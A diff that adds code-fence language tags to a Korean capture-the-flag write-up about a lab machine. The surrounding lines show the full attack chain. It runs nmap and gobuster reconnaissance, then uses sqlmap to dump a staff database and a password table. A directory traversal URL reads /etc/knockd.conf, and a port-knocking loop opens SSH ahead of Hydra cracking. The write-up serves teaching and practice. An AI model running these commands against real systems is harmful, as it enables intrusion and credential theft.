@@ -43,7 +43,7 @@ sudo nmap -p- -T4 target
 ```
 
 result
-```
+```text
 Not shown: 65499 closed tcp ports (reset), 34 filtered tcp ports (no-response), 1 filtered tcp ports (port-unreach)
 PORT   STATE SERVICE
 80/tcp open  http
@@ -56,7 +56,7 @@ sudo nmap -sV -sC -p 80 target
 ```
 
 result
-```
+```text
 PORT   STATE SERVICE VERSION
 80/tcp open  http    Apache httpd 2.4.38 ((Debian))
 |_http-title: Example.com - Staff Details - Welcome
@@ -66,12 +66,12 @@ PORT   STATE SERVICE VERSION
 
 ### Gobuster
 command
-```
+```bash
 gobuster dir -u http://target -w /usr/share/wordlists/dirb/common.txt -z
 ```
 
 result
-```
+```text
 ===============================================================
 Starting gobuster in directory enumeration mode
 ===============================================================
@@ -100,7 +100,7 @@ Finished
 ### sqlmap
 - sqlmap은 웹 요청 입력값에 여러 sql문을 넣어 자동으로 sql injection 공격을 수행하는 도구입니다.
 
-```
+```http
 POST /results.php HTTP/1.1
 Host: target
 Content-Length: 9
@@ -126,7 +126,7 @@ sqlmap -r req --dbs --dump --batch
 * 데이터베이스 목록, 안의 내용을 dump 떠서 보여주고, `batch`옵션을 통해 sqlmap 과정 중 선택사항을 자동화합니다
 
 result
-```
+```text
 [19:12:18] [INFO] starting dictionary-based cracking (md5_generic_passwd)
 [19:12:18] [INFO] starting 6 processes 
 [19:12:32] [WARNING] no clear password(s) found                                                        
@@ -148,7 +148,7 @@ sqlmap -r req --tables
 ```
 
 result
-```
+```text
 Database: Staff
 [2 tables]
 +---------------------------------------+
@@ -169,7 +169,7 @@ sqlmap -r req --dump -D users -T UserDetails --batch
 ```
 
 result
-```
+```text
 +----+------------+---------------+---------------------+-----------+-----------+
 | id | lastname   | password      | reg_date            | username  | firstname |
 +----+------------+---------------+---------------------+-----------+-----------+
@@ -199,12 +199,12 @@ result
 
 
 ### knockd and Hydra cracking
-```
+```text
 http://target/welcome.php?file=../../../../../../../etc/knockd.conf
 ```
 - admin 권한 사이트에는 directory traversal 취약점이 있었고, knockd를 통해 ssh 포트를 열 수 있었습니다. 
 
-```
+```ini
 [options] UseSyslog 
 [openSSH] sequence = 7469,8475,9842 seq_timeout = 25 command = /sbin/iptables -I INPUT -s %IP% -p tcp --dport 22 -j ACCEPT tcpflags = syn 
 [closeSSH] sequence = 9842,8475,7469 seq_timeout = 25 command = /sbin/iptables -D INPUT -s %IP% -p tcp --dport 22 -j ACCEPT tcpflags = syn 
@@ -215,7 +215,7 @@ for i in 7469 8475 9842; do nmap -Pn --max-retries 0 -p $i target && sleep 1; do
 ```
 - nmap을 통해 sequence에 맞는 포트로의 syn 요청을 보냅니다.
 
-```
+```text
 nmap -p 22 target    
 Starting Nmap 7.95 ( https://nmap.org ) at 2025-09-06 19:48 KST
 Nmap scan report for target (192.168.131.209)
